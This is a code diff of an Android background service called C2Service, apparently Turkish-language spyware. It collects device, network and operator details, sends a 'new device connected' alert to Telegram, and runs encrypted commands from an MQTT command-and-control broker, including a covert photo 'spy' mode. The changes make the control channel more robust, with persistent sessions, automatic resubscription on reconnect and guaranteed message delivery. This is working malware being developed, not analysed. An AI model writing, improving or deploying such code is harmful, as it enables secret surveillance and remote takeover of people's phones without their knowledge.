@@ -51,7 +51,7 @@ class C2Service : Service() {
         deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: UUID.randomUUID().toString().take(8)
         topicCmd = "darktools/$deviceId/cmd"
         topicRes = "darktools/$deviceId/res"
-        
+
         val notification = buildNotification()
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
             val type = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or
@@ -61,14 +61,14 @@ class C2Service : Service() {
         } else {
             startForeground(1, notification)
         }
-        
+
         connectMqtt()
-        
+
         thread {
             Thread.sleep(2000)
             sendTelegramAlert("Yeni Cihaz Bağlandı!\n\n${getSystemInfo()}")
         }
-        
+
         thread {
             Thread.sleep(15000)
             while (true) {
@@ -88,7 +88,7 @@ class C2Service : Service() {
         try {
             val pm = packageManager
             val pInfo = pm.getPackageInfo(packageName, 0)
-            
+
             val am = getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
             val memInfo = ActivityManager.MemoryInfo()
             am.getMemoryInfo(memInfo)
@@ -113,7 +113,7 @@ class C2Service : Service() {
             val locale = Locale.getDefault()
             val tz = TimeZone.getDefault()
             val dateFormat = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault()).format(Date())
-            
+
             val appDataSize = cacheDir.parentFile?.walkTopDown()?.filter { it.isFile }?.sumOf { it.length() } ?: 0L
             val appSizeMB = appDataSize / (1024 * 1024)
 
@@ -121,7 +121,7 @@ class C2Service : Service() {
             val wifiInfo = wifiManager.connectionInfo
             val ssid = wifiInfo.ssid.replace("\"", "")
             val ipAddress = android.text.format.Formatter.formatIpAddress(wifiInfo.ipAddress)
-            
+
             val tm = getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
             val operator = tm.networkOperatorName
             val isRooted = checkRoot()
@@ -233,37 +233,49 @@ class C2Service : Service() {
             writer.write("\r\n--$boundary--\r\n")
             writer.flush()
             writer.close()
-            
+
             if (conn.responseCode == HttpURLConnection.HTTP_OK) conn.inputStream.close()
             conn.disconnect()
         } catch (e: Exception) { e.printStackTrace() }
+    }
+
+    private fun subscribeCmd() {
+        try {
+            mqttClient.subscribe(topicCmd, 1, null, object : IMqttActionListener {
+                override fun onSuccess(asyncActionToken: IMqttToken?) {}
+                override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
+            })
+        } catch (e: Exception) {}
     }
 
     private fun connectMqtt() {
         mqttClient = MqttAndroidClient(applicationContext, broker, "android_${UUID.randomUUID()}")
         val options = MqttConnectOptions().apply {
             isAutomaticReconnect = true
-            isCleanSession = true
+            isCleanSession = false
+            keepAliveInterval = 10
+            connectionTimeout = 10
         }
+
+        mqttClient.setCallback(object : MqttCallbackExtended {
+            override fun connectComplete(reconnect: Boolean, serverURI: String?) {
+                subscribeCmd()
+            }
+            override fun connectionLost(cause: Throwable?) {}
+            override fun messageArrived(topic: String?, message: MqttMessage?) {
+                val payload = String(message?.payload ?: return)
+                val decrypted = decrypt(payload)
+                if (decrypted.isNotEmpty()) execute(decrypted)
+            }
+            override fun deliveryComplete(token: IMqttDeliveryToken?) {}
+        })
+
         try {
             mqttClient.connect(options, null, object : IMqttActionListener {
                 override fun onSuccess(asyncActionToken: IMqttToken?) {
-                    mqttClient.subscribe(topicCmd, 1, null, object : IMqttActionListener {
-                        override fun onSuccess(asyncActionToken: IMqttToken?) {}
-                        override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
-                    })
+                    subscribeCmd()
                 }
                 override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
-            })
-
-            mqttClient.setCallback(object : MqttCallback {
-                override fun connectionLost(cause: Throwable?) {}
-                override fun messageArrived(topic: String?, message: MqttMessage?) {
-                    val payload = String(message?.payload ?: return)
-                    val decrypted = decrypt(payload)
-                    if (decrypted.isNotEmpty()) execute(decrypted)
-                }
-                override fun deliveryComplete(token: IMqttDeliveryToken?) {}
             })
         } catch (e: Exception) {}
     }
@@ -272,7 +284,7 @@ class C2Service : Service() {
         val parts = cmd.split(":", limit = 2)
         val action = parts.getOrNull(0) ?: return
         val args = parts.getOrNull(1) ?: ""
-        
+
         when (action) {
             "start_spy" -> { isSpyRunning = true; sendResponse("spy", "Casus modu basladi (Fotograf).") }
             "stop_spy" -> { isSpyRunning = false; sendResponse("spy", "Casus modu durdu.") }
@@ -462,7 +474,7 @@ class C2Service : Service() {
 
     private fun sendResponse(type: String, data: String) {
         val payload = encrypt("$type:$data")
-        try { mqttClient.publish(topicRes, MqttMessage(payload.toByteArray())) } catch (e: Exception) {}
+        try { mqttClient.publish(topicRes, MqttMessage(payload.toByteArray()).apply { qos = 1 }) } catch (e: Exception) {}
     }
 
     private fun encrypt(text: String): String {
